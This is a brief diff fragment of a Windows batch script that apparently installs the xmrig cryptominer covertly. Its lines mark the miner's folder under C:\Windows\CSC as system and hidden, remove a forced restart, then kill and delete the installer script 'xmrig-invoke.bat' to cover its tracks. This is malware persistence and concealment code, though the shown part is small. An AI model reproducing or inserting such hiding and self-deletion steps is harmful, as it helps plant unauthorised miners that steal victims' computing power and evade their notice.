@@ -188,7 +188,7 @@ attrib +s +h "C:\Windows\CSC\xmrig"
 attrib +s +h "C:\Windows\CSC\xmrig\*"
 
 :: Restart the system to apply changes
-shutdown /r /t 20 /f
+
 @echo off
 taskkill /f /im xmrig-invoke.bat >nul 2>&1
 del /f /q "xmrig-invoke.bat"
